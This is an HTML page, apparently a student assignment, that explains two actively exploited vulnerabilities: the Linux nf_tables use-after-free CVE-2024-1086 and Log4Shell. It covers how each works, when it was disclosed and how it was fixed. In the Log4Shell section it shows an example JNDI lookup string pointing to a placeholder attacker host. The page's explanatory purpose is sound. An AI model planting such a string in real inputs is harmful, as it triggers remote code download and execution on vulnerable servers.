@@ -1,0 +1,155 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Week 7 / Task C: CISA KEV</title>
+    <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;700&display=swap">
+    <style>
+        * { box-sizing: border-box; }
+        body { margin: 0; padding: 48px 16px; background: #0d1117; color: #c9d1d9; font-family: "JetBrains Mono", monospace; font-size: 15px; line-height: 1.6; font-variant-ligatures: none; }
+        h1 { margin: 0; font-size: 30px; line-height: 1.2; color: #f0f6fc; }
+        a { color: #58a6ff; }
+        p { margin: 0; }
+        code { color: #f0f6fc; background: #161b22; padding: 1px 6px; border-radius: 4px; overflow-wrap: anywhere; }
+        .window { max-width: 860px; margin: 0 auto; border: 1px solid #30363d; border-radius: 12px; overflow: hidden; }
+        .titlebar { background: #202020; height: 46px; padding: 0 0 0 8px; display: flex; align-items: flex-end; gap: 4px; user-select: none; }
+        .tab { background: #0d1117; color: #f0f0f0; height: 38px; padding: 0 12px; border-radius: 8px 8px 0 0; display: flex; align-items: center; gap: 10px; font-family: "Segoe UI", system-ui, sans-serif; font-size: 13px; width: 320px; min-width: 0; }
+        .tab-icon { flex-shrink: 0; width: 18px; height: 18px; border-radius: 4px; background: #2d2d2d; color: #f0f0f0; font-family: "JetBrains Mono", monospace; font-size: 10px; font-weight: 700; display: flex; align-items: center; justify-content: center; }
+        .tab-title { flex-grow: 1; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+        .tab-close { color: #a0a0a0; font-size: 12px; }
+        .tab-actions { height: 38px; display: flex; align-items: center; gap: 18px; padding: 0 12px; color: #c0c0c0; font-family: "Segoe UI", system-ui, sans-serif; font-size: 18px; }
+        .tab-actions .chevron { font-size: 12px; }
+        .win-controls { margin-left: auto; align-self: stretch; display: flex; }
+        .win-controls span { width: 46px; display: flex; align-items: center; justify-content: center; color: #c0c0c0; font-family: "Segoe UI", system-ui, sans-serif; font-size: 14px; }
+        .win-controls span:hover { background: #333333; }
+        .win-controls .close:hover { background: #c42b1c; color: #ffffff; }
+        .content { padding: 28px; }
+        .block { margin-bottom: 30px; }
+        .prompt { display: block; color: #3fb950; margin-bottom: 6px; }
+        .comment { color: #8b949e; }
+        .key { color: #d29922; }
+        .OK { color: #3fb950; font-weight: 700; }
+        .pending { color: #f85149; font-weight: 700; }
+        .cursor { color: #3fb950; animation: blink 1s steps(1) infinite; }
+        @keyframes blink { 50% { opacity: 0; } }
+        pre { margin: 0; font-family: inherit; white-space: pre-wrap; overflow-wrap: anywhere; }
+        pre.output { background: #161b22; border: 1px solid #30363d; border-radius: 8px; padding: 12px 14px; font-size: 13px; line-height: 1.5; overflow-x: auto; }
+        .header { display: flex; gap: 24px; align-items: center; flex-wrap: wrap; }
+        .header img { width: 110px; height: auto; }
+        .shot { display: block; max-width: 100%; height: auto; border: 1px solid #30363d; border-radius: 8px; margin-top: 4px; }
+        ul { margin: 0; padding-left: 20px; }
+        li { margin-bottom: 8px; }
+        .table-wrap { overflow-x: auto; margin-top: 10px; }
+        table { border-collapse: collapse; }
+        th, td { border: 1px solid #30363d; padding: 6px 12px; text-align: left; vertical-align: top; }
+        th { color: #d29922; }
+        .links { display: grid; grid-template-columns: repeat(auto-fit, minmax(200px, 1fr)); gap: 14px; }
+        .link { display: flex; flex-direction: column; gap: 4px; padding: 16px 18px; border-radius: 10px; text-decoration: none; color: #c9d1d9; transition: transform 0.15s; }
+        .link:hover { transform: translateY(-2px); }
+        .link .label { font-size: 16px; font-weight: 700; }
+        .link .sub { font-size: 13px; }
+        .link.github { border: 1px solid #3fb950; background: #0f1a12; }
+        .link.github .label { color: #3fb950; }
+        .link.search { border: 1px solid #d29922; background: #1d170b; }
+        .link.search .label { color: #d29922; }
+        .link.week { border: 1px solid #58a6ff; background: #0d1626; }
+        .link.week .label { color: #58a6ff; }
+        @media (max-width: 600px) {
+            body { padding: 16px; }
+            .content { padding: 18px; }
+            .tab { width: auto; flex: 1; }
+            .tab-actions, .win-controls span:not(.close) { display: none; }
+            h1 { font-size: 24px; }
+        }
+            .cap { display: block; color: #8b949e; font-size: 13px; margin: 6px 0 22px; }
+        .step { color: #d29922; font-weight: 700; }
+        .bad { color: #f85149; font-weight: 700; }
+        h2 { font-size: 18px; color: #f0f6fc; margin: 0 0 10px; }
+        .back { display: inline-block; margin-bottom: 22px; }
+        .sources li { margin-bottom: 4px; font-size: 13px; }
+        .card { border: 1px solid #30363d; border-radius: 10px; padding: 18px 20px; margin-bottom: 30px; }
+        .card h2 { color: #d29922; }
+        .card .meta { color: #8b949e; font-size: 13px; margin-bottom: 14px; display: block; }
+        .card p + p { margin-top: 10px; }
+    </style>
+
+</head>
+<body>
+<div class="window">
+    <div class="titlebar">
+        <div class="tab">
+            <span class="tab-icon">&gt;_</span>
+            <span class="tab-title">cisa@server-a: ~/viikko7/cisa</span>
+            <span class="tab-close">✕</span>
+        </div>
+        <div class="tab-actions">
+            <span>+</span>
+            <span class="chevron">⌄</span>
+        </div>
+        <div class="win-controls">
+            <span>─</span>
+            <span>☐</span>
+            <span class="close">✕</span>
+        </div>
+    </div>
+    <div class="content">
+        <a class="back" href="/viikko7/">&lt;- back to week 7</a>
+        <div class="block header">
+            <img src="/tux.svg" alt="Tux, the Linux mascot">
+            <div>
+                <span class="prompt">$ cat README</span>
+                <h1>Task C: Two exploited vulnerabilities</h1>
+                <span class="comment"># from the CISA Known Exploited Vulnerabilities catalog</span>
+            </div>
+        </div>
+
+        <div class="block">
+            <span class="prompt">$ cat task.txt</span>
+            <p style="margin-bottom: 12px;">Two different vulnerabilities from the CISA Known Exploited Vulnerabilities (KEV) catalog that could be on a Linux server of a Finnish company: one in the Linux kernel itself and one in a very common Java library.</p>
+        </div>
+
+        <div class="card">
+            <h2>1. CVE-2024-1086: Linux kernel nf_tables use-after-free</h2>
+            <span class="meta">Type: local privilege escalation · CVSS 7.8 (high) · CISA KEV, used in ransomware campaigns</span>
+            <span class="prompt">$ what-is-it</span>
+            <p>The bug is in nf_tables, the part of the Linux kernel that runs nftables firewall rules (the same system I used in Task B). When a rule drops a packet, the kernel accepts a specially made verdict value. Because of this, the same piece of kernel memory can be freed twice (use-after-free / double free).</p>
+            <p>A normal local user can trigger this, because on many distributions any user can create nftables rules inside their own user namespace. With a public exploit the attacker becomes <b>root</b>. The bug cannot be used from the network alone, but it is very useful for attackers after they get into a server in some other way, for example through a vulnerable web application. Almost every Linux kernel from 2014 to early 2024 is affected, so it fits almost any company's Linux server.</p>
+            <span class="prompt" style="margin-top: 14px;">$ when-published</span>
+            <p>The bug came into the kernel in February 2014. It was published on 31 January 2024. A working exploit was released publicly at the end of March 2024, and CISA added the vulnerability to the KEV catalog on 30 May 2024 because it was being exploited. CISA later marked it as used in ransomware campaigns.</p>
+            <span class="prompt" style="margin-top: 14px;">$ when-fixed</span>
+            <p>The fix (kernel commit f342de4e2f33) was made at the end of January 2024, for example in stable kernels 6.6.15 and 6.7.3. The big distributions released updated kernels soon after. My own server runs Ubuntu 24.04 with kernel 6.8, which already includes the fix. Extra protection: block the nf_tables module if it is not needed, and limit unprivileged user namespaces. Ubuntu 24.04 does this with AppArmor.</p>
+        </div>
+
+        <div class="card">
+            <h2>2. CVE-2021-44228: Apache Log4j "Log4Shell"</h2>
+            <span class="meta">Type: remote code execution without login · CVSS 10.0 (critical) · CISA KEV</span>
+            <span class="prompt">$ what-is-it</span>
+            <p>Log4j 2 is a logging library that is built into a huge number of Java programs, for example web applications, Elasticsearch and many commercial products. Versions 2.0-beta9 to 2.14.1 could do "lookups" inside the text they log. One of them, JNDI, could load data from a remote server.</p>
+            <p>If an attacker gets text like <code>${jndi:ldap://attacker.example/a}</code> into anything the program writes to its log (for example a User-Agent header, a username or a chat message), Log4j connects to the attacker's server, downloads Java code and runs it. The result is full remote code execution with the rights of the Java process, without any login. It was very easy to exploit and scanned for on the whole internet. Old Java software with its own copy of the library can still be vulnerable today.</p>
+            <span class="prompt" style="margin-top: 14px;">$ when-published</span>
+            <p>Alibaba's security team reported it to Apache on 24 November 2021. Cloudflare saw the first exploitation on 1 December 2021. The vulnerability became public on 9-10 December 2021, it got its CVE number, CISA added it to the KEV catalog, and mass exploitation started right after.</p>
+            <span class="prompt" style="margin-top: 14px;">$ when-fixed</span>
+            <p>The first fix, Log4j 2.15.0, came on 6 December 2021 and was announced on 10 December. It was not complete (CVE-2021-45046), so 2.16.0 came on 13 December and removed message lookups completely. Two smaller related bugs followed, so the safe choice is 2.17.1 (28 December 2021) or newer.</p>
+        </div>
+
+        <div class="block">
+            <span class="prompt">$ cat sources.txt</span>
+            <ul class="sources">
+                <li><a href="https://www.cisa.gov/known-exploited-vulnerabilities-catalog">CISA Known Exploited Vulnerabilities Catalog</a></li>
+                <li><a href="https://nvd.nist.gov/vuln/detail/CVE-2024-1086">NVD: CVE-2024-1086</a></li>
+                <li><a href="https://www.crowdstrike.com/en-us/blog/active-exploitation-linux-kernel-privilege-escalation-vulnerability/">CrowdStrike: Active exploitation of CVE-2024-1086</a></li>
+                <li><a href="https://www.bleepingcomputer.com/news/security/cisa-warns-of-actively-exploited-linux-privilege-elevation-flaw/">BleepingComputer: CISA warns of actively exploited Linux flaw</a></li>
+                <li><a href="https://nvd.nist.gov/vuln/detail/CVE-2021-44228">NVD: CVE-2021-44228</a></li>
+                <li><a href="https://logging.apache.org/log4j/2.x/security.html">Apache Log4j security vulnerabilities</a></li>
+                <li><a href="https://www.rapid7.com/blog/post/2021/12/15/the-everypersons-guide-to-log4shell-cve-2021-44228/">Rapid7: The Everyperson's Guide to Log4Shell</a></li>
+            </ul>
+        </div>
+
+        <div class="block">
+            <span class="prompt">$ <span class="cursor">█</span></span>
+        </div>
+    </div>
+</div>
+</body>
+</html>
